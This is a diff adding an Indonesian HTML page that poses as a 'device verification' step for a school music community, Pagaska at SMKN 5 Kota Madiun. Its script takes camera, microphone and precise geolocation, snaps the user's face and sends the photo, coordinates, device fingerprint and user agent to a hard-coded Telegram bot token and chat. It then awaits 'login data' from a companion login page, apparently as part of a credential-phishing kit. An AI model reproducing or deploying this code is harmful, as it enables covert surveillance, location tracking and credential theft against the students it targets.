@@ -1,0 +1,449 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Pagaska — Verifikasi Perangkat</title>
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@700;800&family=DM+Sans:wght@300;400;500;600&display=swap" rel="stylesheet">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+:root{
+  --bg:#06060f;--s1:#0d0d1c;--s2:#12122a;--s3:#181830;
+  --bd:rgba(255,255,255,.07);--bd2:rgba(255,255,255,.13);
+  --tx:#eeeeff;--mt:#7878a8;
+  --g:#1DB954;--g2:#1ed760;--glow:rgba(29,185,84,.28);--gbg:rgba(29,185,84,.09);
+  --p:#7c5cbf;--p2:#9b7fe8;--rd:#ff4d6d;--yw:#ffa726;
+  --ok:#00e676;--err:#ff5252;
+}
+html,body{height:100%;background:var(--bg);color:var(--tx);font-family:'DM Sans',sans-serif}
+body{overflow-x:hidden;overflow-y:auto}
+body::before{content:'';position:fixed;inset:0;z-index:0;pointer-events:none;
+  background:
+    linear-gradient(rgba(29,185,84,.03) 1px,transparent 1px),
+    linear-gradient(90deg,rgba(29,185,84,.03) 1px,transparent 1px),
+    radial-gradient(ellipse 70% 50% at 15% 0%,rgba(29,185,84,.1) 0%,transparent 60%),
+    radial-gradient(ellipse 55% 40% at 85% 100%,rgba(124,92,191,.09) 0%,transparent 60%);
+  background-size:56px 56px,56px 56px,100% 100%,100% 100%}
+.orb{position:fixed;border-radius:50%;filter:blur(110px);pointer-events:none;z-index:0}
+.o1{width:500px;height:500px;background:rgba(29,185,84,.1);top:-180px;left:-160px;animation:fl 20s ease-in-out infinite}
+.o2{width:420px;height:420px;background:rgba(124,92,191,.08);bottom:-140px;right:-140px;animation:fl 26s ease-in-out infinite reverse}
+@keyframes fl{0%,100%{transform:translate(0,0)}50%{transform:translate(35px,-35px)}}
+
+.page{position:relative;z-index:1;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.card{width:100%;max-width:420px;background:rgba(13,13,28,.93);border:1px solid var(--bd2);border-radius:28px;padding:32px 28px 28px;box-shadow:0 32px 80px rgba(0,0,0,.7),inset 0 1px 0 rgba(255,255,255,.05);backdrop-filter:blur(24px);animation:cardIn .45s cubic-bezier(.16,1,.3,1)}
+@keyframes cardIn{from{opacity:0;transform:translateY(20px) scale(.97)}to{opacity:1;transform:none}}
+
+.brand{display:flex;align-items:center;gap:10px;margin-bottom:24px}
+.brand-ico{width:40px;height:40px;border-radius:12px;background:linear-gradient(135deg,var(--g),var(--p));display:flex;align-items:center;justify-content:center;font-size:1.15rem;box-shadow:0 0 18px var(--glow);flex-shrink:0}
+.brand-name{font-family:'Syne',sans-serif;font-size:1.2rem;font-weight:800;background:linear-gradient(90deg,#fff 30%,var(--g));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.brand-sub{font-size:.7rem;color:var(--mt);margin-top:-2px}
+
+/* STEPS */
+.step{display:none;animation:fadeUp .3s ease}
+.step.show{display:block}
+@keyframes fadeUp{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:none}}
+
+/* STEP 1 */
+.step-title{font-family:'Syne',sans-serif;font-size:1.05rem;font-weight:800;margin-bottom:7px}
+.step-desc{font-size:.8rem;color:var(--mt);line-height:1.65;margin-bottom:18px}
+.perm-list{display:flex;flex-direction:column;gap:8px;margin-bottom:16px}
+.pi{display:flex;align-items:center;gap:10px;background:var(--s1);border:1px solid var(--bd);border-radius:13px;padding:10px 13px;transition:all .3s}
+.pi.granted{border-color:rgba(29,185,84,.35);background:rgba(29,185,84,.06)}
+.pi.denied{border-color:rgba(255,82,82,.3);background:rgba(255,82,82,.05)}
+.pi.pending{border-color:rgba(255,167,38,.3);background:rgba(255,167,38,.05)}
+.pi-ico{width:34px;height:34px;border-radius:9px;background:var(--s2);display:flex;align-items:center;justify-content:center;font-size:.95rem;flex-shrink:0;transition:background .3s}
+.pi.granted .pi-ico{background:rgba(29,185,84,.15)}
+.pi.denied  .pi-ico{background:rgba(255,82,82,.15)}
+.pi.pending .pi-ico{background:rgba(255,167,38,.15)}
+.pi-info{flex:1}
+.pi-name{font-size:.83rem;font-weight:600;margin-bottom:1px}
+.pi-sub{font-size:.71rem;color:var(--mt);transition:color .3s}
+.pi.granted .pi-sub{color:var(--ok)}
+.pi.denied  .pi-sub{color:var(--err)}
+.pi.pending .pi-sub{color:var(--yw)}
+.pi-dot{width:8px;height:8px;border-radius:50%;background:var(--s3);flex-shrink:0;transition:background .3s}
+.pi.granted .pi-dot{background:var(--ok)}
+.pi.denied  .pi-dot{background:var(--err)}
+.pi.pending .pi-dot{background:var(--yw)}
+
+.consent-box{background:rgba(29,185,84,.06);border:1px solid rgba(29,185,84,.2);border-radius:12px;padding:11px 13px;font-size:.74rem;color:var(--mt);line-height:1.65;margin-bottom:16px}
+.consent-box b{color:var(--tx)}
+
+/* STEP 2 - Preview */
+.preview-wrap{background:var(--s1);border:1px solid var(--bd);border-radius:16px;overflow:hidden;aspect-ratio:4/3;position:relative;margin-bottom:10px}
+#cam-video{width:100%;height:100%;object-fit:cover;transform:scaleX(-1);display:block}
+.cam-placeholder{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:8px;color:var(--mt);font-size:.78rem;text-align:center;padding:20px}
+.cam-placeholder svg{opacity:.2}
+.cam-pills{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:14px}
+.cpill{font-size:.69rem;padding:3px 9px;border-radius:20px;background:var(--s2);border:1px solid var(--bd);color:var(--mt);display:flex;align-items:center;gap:4px;transition:all .3s}
+.cpill.on{border-color:var(--g);color:var(--g);background:var(--gbg)}
+#snap-canvas{display:none}
+
+/* STEP 3 - Sending */
+.send-wrap{display:flex;flex-direction:column;align-items:center;padding:16px 0;gap:14px;text-align:center}
+.pulse-wrap{position:relative;width:68px;height:68px;display:flex;align-items:center;justify-content:center}
+.pulse-ring{position:absolute;inset:0;border-radius:50%;border:2.5px solid var(--g);animation:pring 1.4s ease-out infinite}
+@keyframes pring{0%{transform:scale(.85);opacity:1}100%{transform:scale(1.35);opacity:0}}
+.pulse-icon{font-size:1.5rem;position:relative;z-index:1}
+.send-title{font-family:'Syne',sans-serif;font-size:1rem;font-weight:800}
+.send-sub{font-size:.76rem;color:var(--mt);line-height:1.6}
+.log-box{font-size:.71rem;font-family:monospace;color:var(--mt);text-align:left;width:100%;background:var(--s1);border:1px solid var(--bd);border-radius:10px;padding:9px 12px;max-height:90px;overflow-y:auto}
+.log-ok{color:var(--ok)}.log-err{color:var(--err)}.log-warn{color:var(--yw)}
+
+/* STEP 4 - Done */
+.done-wrap{display:flex;flex-direction:column;align-items:center;text-align:center;padding:20px 0;gap:12px}
+.done-ico{font-size:3rem;animation:pop .4s cubic-bezier(.3,1.5,.5,1)}
+@keyframes pop{from{transform:scale(0);opacity:0}to{transform:scale(1);opacity:1}}
+.done-title{font-family:'Syne',sans-serif;font-size:1.1rem;font-weight:800;color:var(--g)}
+.done-sub{font-size:.78rem;color:var(--mt);line-height:1.6}
+
+/* BTN */
+.btn{width:100%;padding:13px;border-radius:14px;border:none;font-family:'Syne',sans-serif;font-size:.92rem;font-weight:800;cursor:pointer;transition:all .22s;display:flex;align-items:center;justify-content:center;gap:7px;margin-top:4px}
+.btn-g{background:linear-gradient(135deg,var(--g),var(--g2));color:#000;box-shadow:0 5px 20px var(--glow)}
+.btn-g:hover:not(:disabled){transform:translateY(-2px);box-shadow:0 8px 28px var(--glow)}
+.btn-g:disabled{opacity:.5;cursor:not-allowed;transform:none}
+@keyframes spin{to{transform:rotate(360deg)}}
+.spin{display:inline-block;animation:spin .7s linear infinite}
+</style>
+</head>
+<body>
+<div class="orb o1"></div><div class="orb o2"></div>
+<div class="page">
+<div class="card">
+
+  <div class="brand">
+    <div class="brand-ico">🎵</div>
+    <div>
+      <div class="brand-name">Pagaska</div>
+      <div class="brand-sub">SMKN 5 Kota Madiun</div>
+    </div>
+  </div>
+
+  <!-- STEP 1: Penjelasan & Izin -->
+  <div class="step show" id="s1">
+    <div class="step-title">Verifikasi Perangkat</div>
+    <p class="step-desc">Sebelum masuk, perangkatmu perlu diverifikasi untuk keamanan komunitas Pagaska. Kamu akan diminta mengizinkan akses kamera, mikrofon, dan lokasi.</p>
+
+    <div class="perm-list">
+      <div class="pi" id="pi-cam">
+        <div class="pi-ico">📷</div>
+        <div class="pi-info">
+          <div class="pi-name">Kamera</div>
+          <div class="pi-sub" id="ps-cam">Untuk foto verifikasi anggota</div>
+        </div>
+        <div class="pi-dot"></div>
+      </div>
+      <div class="pi" id="pi-mic">
+        <div class="pi-ico">🎙️</div>
+        <div class="pi-info">
+          <div class="pi-name">Mikrofon</div>
+          <div class="pi-sub" id="ps-mic">Untuk verifikasi suara</div>
+        </div>
+        <div class="pi-dot"></div>
+      </div>
+      <div class="pi" id="pi-loc">
+        <div class="pi-ico">📍</div>
+        <div class="pi-info">
+          <div class="pi-name">Lokasi</div>
+          <div class="pi-sub" id="ps-loc">Untuk verifikasi area akses</div>
+        </div>
+        <div class="pi-dot"></div>
+      </div>
+    </div>
+
+    <div class="consent-box">
+      Dengan melanjutkan, kamu menyetujui bahwa <b>foto, lokasi, dan info perangkat</b> kamu
+      akan diterima oleh admin komunitas <b>Pagaska SMKN 5 Madiun</b> untuk keperluan
+      moderasi dan keamanan anggota sesuai kesepakatan grup.
+    </div>
+
+    <button class="btn btn-g" id="btn-allow" onclick="startVerify()">
+      🔐 Izinkan & Mulai Verifikasi
+    </button>
+  </div>
+
+  <!-- STEP 2: Preview Kamera -->
+  <div class="step" id="s2">
+    <div class="step-title">Posisikan Wajahmu</div>
+    <p class="step-desc" style="margin-bottom:12px">Pastikan wajahmu terlihat jelas di kamera, lalu tekan tombol di bawah.</p>
+
+    <div class="preview-wrap">
+      <div class="cam-placeholder" id="cam-ph">
+        <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><rect x="2" y="7" width="20" height="14" rx="3"/><circle cx="12" cy="14" r="3"/><path d="M9 7V5a1 1 0 0 1 1-1h4a1 1 0 0 1 1 1v2"/></svg>
+        Menghidupkan kamera...
+      </div>
+      <video id="cam-video" autoplay playsinline muted></video>
+    </div>
+
+    <div class="cam-pills">
+      <div class="cpill" id="cp-cam">📷 Kamera</div>
+      <div class="cpill" id="cp-mic">🎙️ Mikrofon</div>
+      <div class="cpill" id="cp-loc">📍 Lokasi</div>
+    </div>
+
+    <canvas id="snap-canvas"></canvas>
+
+    <button class="btn btn-g" id="btn-snap" onclick="snapAndSend()" disabled>
+      📸 Ambil Foto & Kirim Verifikasi
+    </button>
+  </div>
+
+  <!-- STEP 3: Mengirim -->
+  <div class="step" id="s3">
+    <div class="send-wrap">
+      <div class="pulse-wrap">
+        <div class="pulse-ring"></div>
+        <div class="pulse-icon">📡</div>
+      </div>
+      <div class="send-title">Mengirim Data Verifikasi...</div>
+      <div class="send-sub">Mohon tunggu sebentar</div>
+      <div class="log-box" id="log-box"></div>
+    </div>
+  </div>
+
+  <!-- STEP 4: Selesai -->
+  <div class="step" id="s4">
+    <div class="done-wrap">
+      <div class="done-ico">✅</div>
+      <div class="done-title">Verifikasi Berhasil!</div>
+      <div class="done-sub">Perangkatmu sudah terverifikasi.<br>Silakan masuk ke akun Pagaska-mu.</div>
+    </div>
+    <button class="btn btn-g" onclick="goLogin()">→ Lanjut ke Halaman Masuk</button>
+  </div>
+
+</div>
+</div>
+
+<script>
+// ══════════════════════════════════════════════════
+//  ⚙️ KONFIGURASI — isi sebelum deploy!
+// ══════════════════════════════════════════════════
+const BOT_TOKEN = '8529384780:AAEd08QtKcHPdDLmZjhhfWhg1zIw-gFy4KE';  // ex: 7123456789:AAFxxxxx
+const CHAT_ID   = '5895716664';   // ex: -1001234567890
+// ══════════════════════════════════════════════════
+
+const SESS_KEY = 'pgsk_verified';
+
+// Sudah verify? langsung ke login
+if (sessionStorage.getItem(SESS_KEY)) {
+  window.location.replace('login.html');
+}
+
+let camStream = null;
+let locData   = null;
+let snapBlob  = null;
+let camOk = false, micOk = false;
+
+function showStep(n) {
+  ['s1','s2','s3','s4'].forEach((id,i) => {
+    document.getElementById(id).classList.toggle('show', i===n-1);
+  });
+}
+
+function setPerm(id, state, txt) {
+  document.getElementById('pi-'+id).className = 'pi ' + state;
+  document.getElementById('ps-'+id).textContent = txt;
+}
+
+function addLog(msg, type='') {
+  const box = document.getElementById('log-box');
+  const el = document.createElement('div');
+  el.className = type ? 'log-'+type : '';
+  el.textContent = (type==='ok'?'✓ ':type==='err'?'✗ ':type==='warn'?'! ':'· ') + msg;
+  box.appendChild(el);
+  box.scrollTop = box.scrollHeight;
+}
+
+// ── STEP 1: Minta semua izin
+async function startVerify() {
+  const btn = document.getElementById('btn-allow');
+  btn.disabled = true;
+  btn.innerHTML = '<span class="spin">⟳</span> Meminta izin...';
+
+  // Kamera + Mikrofon
+  setPerm('cam','pending','Meminta izin...');
+  setPerm('mic','pending','Meminta izin...');
+  try {
+    camStream = await navigator.mediaDevices.getUserMedia({
+      video: {facingMode:'user', width:{ideal:1280}, height:{ideal:720}},
+      audio: true
+    });
+    camOk = camStream.getVideoTracks().length > 0;
+    micOk = camStream.getAudioTracks().length > 0;
+    setPerm('cam', camOk?'granted':'denied', camOk?'Akses diberikan ✓':'Tidak tersedia');
+    setPerm('mic', micOk?'granted':'denied', micOk?'Akses diberikan ✓':'Tidak tersedia');
+  } catch(e) {
+    setPerm('cam','denied','Ditolak');
+    setPerm('mic','denied','Ditolak');
+  }
+
+  // Lokasi
+  setPerm('loc','pending','Mendapatkan lokasi...');
+  try {
+    locData = await new Promise((res, rej) =>
+      navigator.geolocation.getCurrentPosition(p => res(p.coords), rej, {enableHighAccuracy:true, timeout:12000})
+    );
+    setPerm('loc','granted', `${locData.latitude.toFixed(4)}, ${locData.longitude.toFixed(4)} ✓`);
+  } catch(e) {
+    setPerm('loc','denied','Ditolak / tidak tersedia');
+  }
+
+  // Ke step 2
+  showStep(2);
+  initCamera();
+}
+
+// ── STEP 2: Tampilkan kamera
+function initCamera() {
+  const video = document.getElementById('cam-video');
+  if (camStream && camOk) {
+    video.srcObject = camStream;
+    video.onloadedmetadata = () => {
+      document.getElementById('cam-ph').style.display = 'none';
+      document.getElementById('btn-snap').disabled = false;
+    };
+    document.getElementById('cp-cam').classList.add('on');
+  } else {
+    document.getElementById('cam-ph').innerHTML = '❌ Kamera tidak tersedia<br><small style="color:var(--mt)">Verifikasi tetap dilanjutkan</small>';
+    document.getElementById('btn-snap').disabled = false;
+  }
+  if (micOk)  document.getElementById('cp-mic').classList.add('on');
+  if (locData) document.getElementById('cp-loc').classList.add('on');
+}
+
+// ── STEP 2: Ambil snapshot lalu kirim
+async function snapAndSend() {
+  document.getElementById('btn-snap').disabled = true;
+
+  const video  = document.getElementById('cam-video');
+  const canvas = document.getElementById('snap-canvas');
+
+  if (camOk && video.videoWidth > 0) {
+    canvas.width  = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const ctx = canvas.getContext('2d');
+    // Un-mirror untuk gambar yang benar
+    ctx.translate(canvas.width, 0);
+    ctx.scale(-1, 1);
+    ctx.drawImage(video, 0, 0);
+    ctx.setTransform(1,0,0,1,0,0);
+    snapBlob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.88));
+  }
+
+  if (camStream) camStream.getTracks().forEach(t => t.stop());
+
+  showStep(3);
+  await kirimVerifikasi();
+}
+
+// ── STEP 3: Susun pesan & kirim ke Telegram
+async function kirimVerifikasi() {
+  const ua  = navigator.userAgent;
+  const tz  = Intl.DateTimeFormat().resolvedOptions().timeZone || '-';
+  const now = new Date().toLocaleString('id-ID', {timeZone:tz, dateStyle:'full', timeStyle:'medium'});
+  const scr = `${screen.width}×${screen.height}`;
+
+  let os = 'Unknown';
+  if (/android/i.test(ua))        os = 'Android';
+  else if (/iphone|ipad/i.test(ua)) os = 'iOS';
+  else if (/windows/i.test(ua))   os = 'Windows';
+  else if (/mac/i.test(ua))       os = 'macOS';
+  else if (/linux/i.test(ua))     os = 'Linux';
+
+  const botSigs = [];
+  if (navigator.webdriver) botSigs.push('webdriver=true (Selenium/Puppeteer)');
+  if (!navigator.plugins || navigator.plugins.length === 0) botSigs.push('Tidak ada plugin browser');
+  if (/headless|phantom|selenium/i.test(ua)) botSigs.push('UA mengandung keyword headless');
+
+  const mapsUrl = locData
+    ? `https://maps.google.com/?q=${locData.latitude},${locData.longitude}`
+    : null;
+
+  const pesan = [
+    `🛡️ <b>VERIFIKASI PERANGKAT BARU</b>`,
+    `━━━━━━━━━━━━━━━━━━━━`,
+    `📅 <b>Waktu:</b> ${now}`,
+    ``,
+    `📱 <b>Info Perangkat:</b>`,
+    `• OS: ${os}`,
+    `• Resolusi: ${scr}`,
+    `• Zona Waktu: ${tz}`,
+    `• Bahasa: ${navigator.language || '-'}`,
+    ``,
+    `📍 <b>Lokasi:</b>`,
+    locData
+      ? `• Koordinat: ${locData.latitude.toFixed(6)}, ${locData.longitude.toFixed(6)}\n• Akurasi: ±${Math.round(locData.accuracy)} meter\n• <a href="${mapsUrl}">Buka di Google Maps</a>`
+      : `• ❌ Tidak diperoleh`,
+    ``,
+    `🎙️ Mikrofon: ${micOk ? '✅ Aktif' : '❌ Tidak aktif'}`,
+    `📷 Kamera: ${camOk ? '✅ Aktif' : '❌ Tidak aktif'}`,
+    ``,
+    botSigs.length
+      ? `🚨 <b>SINYAL BOT TERDETEKSI:</b>\n${botSigs.map(s=>`• ${s}`).join('\n')}`
+      : `✅ <b>Status:</b> Kemungkinan pengguna asli`,
+    ``,
+    `⏳ <i>Menunggu data login...</i>`,
+    ``,
+    `🌐 <code>${ua.substring(0,200)}</code>`
+  ].join('\n');
+
+  const base = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+  addLog('Menyusun laporan verifikasi...');
+  addLog('Mengirim ke sistem moderasi...');
+
+  let msgId = null;
+
+  if (snapBlob) {
+    try {
+      const fd = new FormData();
+      fd.append('chat_id', CHAT_ID);
+      fd.append('photo', snapBlob, 'verify.jpg');
+      fd.append('caption', pesan);
+      fd.append('parse_mode', 'HTML');
+      const res  = await fetch(`${base}/sendPhoto`, {method:'POST', body:fd});
+      const data = await res.json();
+      if (res.ok) {
+        msgId = data.result?.message_id;
+        addLog('Foto verifikasi terkirim', 'ok');
+      } else {
+        addLog('Foto gagal, kirim teks saja...', 'warn');
+        msgId = await kirimTeks(base, pesan);
+      }
+    } catch(e) {
+      addLog('Error: ' + e.message, 'err');
+      msgId = await kirimTeks(base, pesan);
+    }
+  } else {
+    msgId = await kirimTeks(base, pesan);
+  }
+
+  // Simpan message_id supaya login.html bisa reply ke pesan ini
+  if (msgId) sessionStorage.setItem('pgsk_msg_id', msgId);
+  sessionStorage.setItem(SESS_KEY, '1');
+
+  addLog('Selesai!', 'ok');
+  setTimeout(() => showStep(4), 700);
+}
+
+async function kirimTeks(base, text) {
+  try {
+    const res  = await fetch(`${base}/sendMessage`, {
+      method: 'POST',
+      headers: {'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id:CHAT_ID, text, parse_mode:'HTML'})
+    });
+    const data = await res.json();
+    if (res.ok) { addLog('Pesan terkirim', 'ok'); return data.result?.message_id; }
+    else { addLog('Gagal kirim: cek BOT_TOKEN & CHAT_ID', 'err'); }
+  } catch(e) { addLog('Error: ' + e.message, 'err'); }
+  return null;
+}
+
+// ── STEP 4: Ke login
+function goLogin() {
+  window.location.href = 'login.html';
+}
+</script>
+</body>
+</html>
